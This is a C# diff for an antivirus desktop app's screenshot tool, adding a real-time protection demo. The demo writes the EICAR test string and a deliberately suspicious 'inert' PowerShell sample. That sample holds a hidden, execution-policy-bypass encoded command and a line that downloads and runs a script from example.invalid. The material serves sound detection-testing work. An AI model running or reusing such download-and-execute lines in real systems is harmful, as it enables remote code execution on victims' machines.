@@ -12,7 +12,7 @@ namespace Upline.Security.Desktop.Infrastructure;
 /// Outil de documentation : parcourt les pages de l'interface réelle, connectée au service,
 /// et enregistre une capture PNG de chacune. N'est actif qu'avec --capture-screenshots.
 /// </summary>
-public sealed class ScreenshotCapture(Window window, ShellViewModel shell, AgentConnection connection, string outputDirectory, string? demoScanDirectory = null, string? demoUpdateDirectory = null)
+public sealed class ScreenshotCapture(Window window, ShellViewModel shell, AgentConnection connection, string outputDirectory, string? demoScanDirectory = null, string? demoUpdateDirectory = null, string? demoRealtimeDirectory = null)
 {
     private static readonly string[] Pages =
     [
@@ -51,8 +51,13 @@ public sealed class ScreenshotCapture(Window window, ShellViewModel shell, Agent
                 index = await CaptureDemoScanAsync(index, log);
             }
 
+            if (demoRealtimeDirectory is not null)
+            {
+                index = await CaptureDemoRealtimeAsync(index, log);
+            }
+
             LocalizationManager.Instance.SetCulture(CultureInfo.GetCultureInfo("en-US"));
-            foreach (var page in new[] { "dashboard", "scan", "threats", "reports", "updates" })
+            foreach (var page in new[] { "dashboard", "protection", "scan", "threats", "reports", "updates" })
             {
                 await CaptureAsync(page, $"{index++:00}-{page}-en.png", log);
             }
@@ -107,6 +112,83 @@ public sealed class ScreenshotCapture(Window window, ShellViewModel shell, Agent
             await Task.Delay(900);
             await SnapAsync($"{index++:00}-quarantine-confirm-fr.png", log);
             q.CancelConfirmationCommand.Execute(null);
+        }
+
+        return index;
+    }
+
+    /// <summary>
+    /// Démonstration réelle de la protection en temps réel : le dossier préparé par la CI est ajouté
+    /// aux dossiers surveillés par le service, puis le fichier de test EICAR (inoffensif, reconstitué
+    /// ici), un script suspect inerte et un fichier sain y sont écrits. Aucune analyse n'est lancée :
+    /// le service doit isoler la menace de lui-même. L'interrupteur est ensuite coupé puis rétabli.
+    /// </summary>
+    private async Task<int> CaptureDemoRealtimeAsync(int index, List<string> log)
+    {
+        await CaptureAsync("protection", $"{index++:00}-protection-realtime-fr.png", log);
+        if (shell.CurrentPage is not ProtectionViewModel protection)
+        {
+            log.Add("protection page not available");
+            return index;
+        }
+
+        Directory.CreateDirectory(demoRealtimeDirectory!);
+        protection.NewFolder = demoRealtimeDirectory!;
+        protection.AddFolderCommand.Execute(null);
+        await protection.SaveSettingsAsync();
+        log.Add($"realtime settings: {protection.SettingsMessage} state={protection.RealtimeStatusText}");
+        await Task.Delay(1000);
+
+        string[] eicar = ["X5O!P%@AP[4\\PZX54(P^)7CC)7}$", "EICAR-STANDARD-", "ANTIVIRUS-TEST-FILE!$H+H*"];
+        var download = Path.Combine(demoRealtimeDirectory!, "Telechargements");
+        Directory.CreateDirectory(download);
+        await File.WriteAllTextAsync(Path.Combine(download, "lisez-moi.txt"), "UPLINE SECURITY - fichier sain.");
+        await File.WriteAllTextAsync(Path.Combine(download, "maj-pilote.ps1"),
+            "# Echantillon de test UPLINE (inerte)\npowershell.exe -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -EncodedCommand VABlAHMAdAAgAFUAUABMAEkATgBFACAAaQBuAGUAcgB0AGUAIAB1AG4AaQBxAHUAZQBtAGUAbgB0ACAAcABvAHUAcgAgAGwAZQBzACAAdABlAHMAdABzAA==\n$p = [Text.Encoding]::Unicode.GetString([Convert]::FromBase64String($payload))\nIEX (New-Object Net.WebClient).DownloadString('http://example.invalid/a.ps1')\n");
+        var threat = Path.Combine(download, "facture-2026.com");
+        await File.WriteAllTextAsync(threat, string.Concat(eicar), System.Text.Encoding.ASCII);
+        log.Add($"realtime demo files written in {download}");
+
+        var deadline = DateTime.UtcNow.AddSeconds(45);
+        while (File.Exists(threat) && DateTime.UtcNow < deadline)
+        {
+            await Task.Delay(250);
+        }
+
+        log.Add($"realtime demo: eicar isolated={!File.Exists(threat)}");
+        await Task.Delay(2500);
+        await CaptureAsync("protection", $"{index++:00}-protection-realtime-blocked-fr.png", log);
+        if (FindScrollViewer(window) is { } scroller)
+        {
+            scroller.ScrollToEnd();
+            await Task.Delay(900);
+            await SnapAsync($"{index++:00}-protection-realtime-detections-fr.png", log);
+        }
+
+        foreach (var page in new[] { "threats", "quarantine", "history", "dashboard" })
+        {
+            await CaptureAsync(page, $"{index++:00}-{page}-after-realtime-fr.png", log);
+        }
+
+        // Interrupteur : désactivation réelle par le service, puis réactivation.
+        shell.Navigate("protection");
+        await Task.Delay(1500);
+        if (shell.CurrentPage is ProtectionViewModel page2)
+        {
+            page2.Enabled = false;
+            await Task.Delay(2500);
+            log.Add($"realtime disabled: {page2.RealtimeStatusText} {page2.SettingsMessage}");
+            await SnapAsync($"{index++:00}-protection-realtime-disabled-fr.png", log);
+            await CaptureAsync("dashboard", $"{index++:00}-dashboard-realtime-disabled-fr.png", log);
+
+            shell.Navigate("protection");
+            await Task.Delay(1500);
+            if (shell.CurrentPage is ProtectionViewModel page3)
+            {
+                page3.Enabled = true;
+                await Task.Delay(2500);
+                log.Add($"realtime re-enabled: {page3.RealtimeStatusText}");
+            }
         }
 
         return index;
